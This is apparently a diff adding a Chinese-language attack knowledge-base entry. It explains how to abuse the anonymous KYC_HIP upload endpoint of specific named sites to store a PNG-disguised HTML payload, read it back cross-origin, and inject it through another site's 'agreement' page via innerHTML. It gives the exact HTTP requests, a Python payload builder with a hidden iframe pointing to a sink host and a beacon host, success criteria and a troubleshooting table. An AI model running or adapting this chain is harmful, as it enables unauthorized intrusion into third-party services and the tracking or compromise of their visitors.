@@ -1,0 +1,122 @@
+# qtyl001.com / qitian.me  KYC_HIP 匿名上传 = 可控 HTML 载体（跨 host 可读）
+
+## 0. 一句话
+
+`/hall/api/backstage/upload` 的 **`Upload-Business-Id` 决定内容处理策略**：
+`publicityPlaza` 走「图片解码 + 重编码」（`.svgz` 全 416 / 4112416），而 `KYC_HIP` 只按图片魔数放行后
+**按原字节落盘**。于是「8 字节 PNG 魔数 + 任意 HTML/SVG」的复合体可以存进私桶，
+再经前端域名匿名回读（`ACAO: *`），作为跨源 HTML 载体使用。
+
+> 与 KB 负面条目 #1354 的关系：#1354 的结论（重编码清洗）只对 `publicityPlaza` 成立；
+> KYC_HIP 业务路径不是同一套处理，勿用 #1354 反证本路线。
+
+## 1. 前置
+
+- 目标可达；**无需账号 / Cookie / CSRF** —— 游客 staticToken 由 `getSysInfo` 匿名下发。
+- `qtyl001.com` 直连可能证书 CN 不匹配（加 `-k`）或 TLS `unexpected eof`（走平台出口代理）。
+- 本机有 HTTP 代理时一律显式指定，避免代理页造成假阴性。
+
+## 2. 取游客 token
+
+```http
+GET /hall/api/gohal/getSysInfo?siteCode=1169&currency=USDT&language=en&platformType=5&osType=4 HTTP/1.1
+Host: www.qitian.me
+sitecode: 1169
+domain: qitian.me
+```
+
+响应：
+
+```json
+{"code":1,"data":{"token":"<GUEST_TOKEN>", ...}}
+```
+
+## 3. 造载体并匿名上传
+
+```python
+body = ('<body><iframe id="__control channelframe" '
+        'src="https://<SINK_HOST>/s/<ID>" '
+        'style="position:fixed;width:0;height:0;left:-1000px;border:0"></iframe>'
+        '<img src="http://<BEACON_HOST>/px.gif" width="1" height="1"></body>')
+open('k1.svgz','wb').write(bytes.fromhex('89504e470d0a1a0a') + body.encode())
+# 224B；PNG 魔数只为过内容嗅探，后面是纯文本
+```
+
+```http
+POST /hall/api/backstage/upload?currency=USDT&language=en&platformType=5&osType=4&siteCode=1169 HTTP/1.1
+Host: www.qitian.me
+Token: <GUEST_TOKEN>
+Device: <随机 UUID4>
+Sitecode: 1169
+X-Device: 1-1
+Domain: qitian.me
+Upload-Business-Id: KYC_HIP
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="uploadfile"; filename="k1.svgz"
+Content-Type: application/octet-stream
+
+<224 bytes>
+------X--
+```
+
+响应：
+
+```json
+{"code":1,"msg":"返回成功","data":{"url":"{$WG_BUCKET_SITE$}/siteadmin/private/kyc/hip/<32hex>.svgz?Expires=<ts>&OSSAccessKeyId=<AK_ID>&Signature=<SIG>"}}
+```
+
+## 4. 跨 host 匿名回读（关键判据）
+
+把 `data.url` 的 host 换掉（签名不绑 Host），末尾追加 `&zz=.html`（供「前端会追加 .html」的场景吞掉后缀）：
+
+```http
+GET /siteadmin/private/kyc/hip/<32hex>.svgz?Expires=<ts>&OSSAccessKeyId=<AK_ID>&Signature=<SIG>&zz=.html HTTP/1.1
+Host: qtyl001.com
+Origin: https://nanac.memenana.com
+```
+
+判据（必须逐条满足）：
+
+```
+HTTP/2 200
+content-length: 224                      ← 等于上传件大小
+content-type: binary/octet-stream
+access-control-allow-origin: *
+etag "<与本地 md5 一致>"
+```
+
+- `content-length` / md5 与上传件一致 → **没有被解码重编码**；
+- `ACAO: *` → 浏览器可跨源读正文；
+- 追加 `&zz=` 后仍 200 → V1 签名只覆盖 path + Expires，额外 query 不破坏签名。
+
+## 5. 业务 id 差异表（本环境实测）
+
+| Upload-Business-Id | 载体 | 结果 |
+|---|---|---|
+| `publicityPlaza`（默认思路） | PNG魔数+HTML `.svgz` | 416 `{"errorCode":4112416}` |
+| `publicityPlaza` | 真PNG+尾部HTML / iTXt | 200 但回读被重编码成 90B 净化 image/png |
+| **`KYC_HIP`** | **PNG魔数+HTML `.svgz`（224B）** | **200，原字节落盘，回读 224B 一致 + ACAO:*** |
+| 任意 | PNG魔数+HTML `.png` | 417 `{"errorCode":4112417}` |
+
+推论：碰到同类「上传 → 取对象 → 跨源渲染」链路，**先枚举业务 id**（KYC_HIP / kyc / hip / avatar / plaza / …），
+再判「回读字节是否与上传件一致」，别只按扩展名白名单下结论。
+
+## 6. 下游用法（示例：nanac agreement）
+
+`https://nanac.memenana.com/nana/agreement?page=` 会把 page 拼成 `/<page>.html` 后跨源拉取。
+把 page 设为 `/qtyl001.com/siteadmin/private/kyc/hip/<32hex>.svgz?Expires=...&zz=`（URL 编码），
+前端追加的 `.html` 落进 `zz`，路径仍是 `.svgz`，对象被当成文本 split 后 innerHTML 渲染。
+详见 KB `nanac-agreement-page-crossorigin-html-innerhtml-injection`。
+
+## 7. 失败时的常见原因
+
+| 现象 | 原因 |
+|---|---|
+| 416 / errorCode 4112416 | 业务 id 走了重编码路径（默认/publicityPlaza） |
+| 417 / errorCode 4112417 | 扩展名与内容嗅探不匹配（PNG 魔数 + `.png`） |
+| 上传 200 但回读只有 90B | 被解码重编码（业务 id 不对） |
+| 回读 403 | `Expires` 已过期，重新上传取新签名 |
+| 回读 SSL / CN 错误 | 直连 qtyl001 需 `-k`，或走出口代理 |
+| CORS 报错 | 用了不带 `ACAO` 的其它 host/对象；本桶有 `ACAO: *` |
